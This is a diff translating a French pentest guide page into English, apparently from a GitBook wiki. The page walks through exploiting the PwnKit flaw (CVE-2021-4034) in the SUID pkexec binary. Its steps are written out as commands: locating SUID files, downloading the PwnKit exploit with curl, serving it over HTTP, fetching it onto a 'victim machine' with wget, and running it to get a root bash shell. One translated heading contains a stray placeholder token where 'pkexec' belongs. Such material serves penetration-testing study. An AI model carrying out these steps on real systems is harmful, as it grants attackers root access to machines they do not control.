@@ -2,47 +2,47 @@
 icon: id-card
 ---
 
-# SUID (Pkexec) - Élévation de privilèges Linux
+# SUID (Pkexec) - Linux Privilege Escalation
 
 {% hint style="info" %}
-La vulnérabilité **CVE-2021-4034** (PwnKit) dans **pkexec** de **polkit** permet une escalade locale des privilèges sous Linux. En exploitant une mauvaise validation des arguments, un attaquant peut exécuter du code avec des droits root. Cette faille critique, facilement exploitable, affecte de nombreuses distributions et nécessite une mise à jour urgente de polkit.
+The **CVE-2021-4034** vulnerability (PwnKit) in **pkexec** of **polkit** allows local Linux privilege escalation. By using an incorrect validation of arguments, an attacker can execute code with root privileges. This critical flaw, easily exploitable, affects many distributions and requires an urgent update of polkit.
 {% endhint %}
 
 {% embed url="https://github.com/ly4k/PwnKit" %}
 
-### Étapes pour exploiter le binaire SUID `pkexec`
+### Steps to exploit the ZXQMASK1ZQ SUID binary
 
-**Identifier les fichiers avec le bit SUID activé**
+**Identify files with the SUID bit enabled**
 
-Pour rechercher les fichiers dotés du bit SUID (permettant une exécution avec les privilèges du propriétaire, souvent `root`), utilisez la commande :
+To search for files with SUID bit (allowing execution with owner privileges, often `root`), use the command:
 
 ```bash
 find / -perm -4000 2>/dev/null
 ```
 
-Parmi les résultats, repérez le binaire vulnérable **`pkexec`**.
+Among the results, identify the vulnerable binary **`pkexec`**.
 
 <figure><img src="../../.gitbook/assets/image (2707).png" alt=""><figcaption></figcaption></figure>
 
-### Exploitation de la vulnérabilité
+## Vulnerability Exploitation
 
-**Télécharger l'exploit sur la machine attaquante**
+**Download the exploit on the attacking machine**
 
-Depuis votre machine attaquante, téléchargez le script d'exploitation :
+From the attacker machine, download the exploit script:
 
 ```bash
 curl -fsSL https://raw.githubusercontent.com/ly4k/PwnKit/main/PwnKit -o PwnKit
 ```
 
-**Transférer l'exploit sur la machine victime**
+**Transfer the exploit to the victim machine**
 
-Pour transférer l'exploit, lancez un serveur HTTP simple sur la machine attaquante :
+To transfer the exploit, run a simple HTTP server on the attacking machine:
 
 ```bash
 python3 -m http.server 80
 ```
 
-Sur la machine victime, téléchargez le fichier et attribuez-lui les droits d'exécution :
+On the victim machine, download the file and grant execution permissions:
 
 ```bash
 wget http://10.10.10.10/PwnKit
@@ -54,11 +54,11 @@ chmod +x PwnKit
 
 <figure><img src="../../.gitbook/assets/image (2708).png" alt=""><figcaption></figcaption></figure>
 
-#### Exécuter l'exploit
+Run the exploit
 
-Une fois le fichier prêt, vous pouvez exécuter des commandes avec des privilèges root. Par exemple :
+Once the file is ready, you can execute commands with root privileges. For example:
 
-* Pour afficher l'identité de l'utilisateur (`id`) :
+* To display user ID (`id`):
 
 ```bash
 ./PwnKit '<command>'
@@ -70,7 +70,7 @@ Une fois le fichier prêt, vous pouvez exécuter des commandes avec des privilè
 
 <figure><img src="../../.gitbook/assets/image (2709).png" alt=""><figcaption></figcaption></figure>
 
-* Pour obtenir une session bash avec les privilèges root :
+* To get a bash session with root privileges:
 
 ```bash
 ./PwnKit 'bash -p'
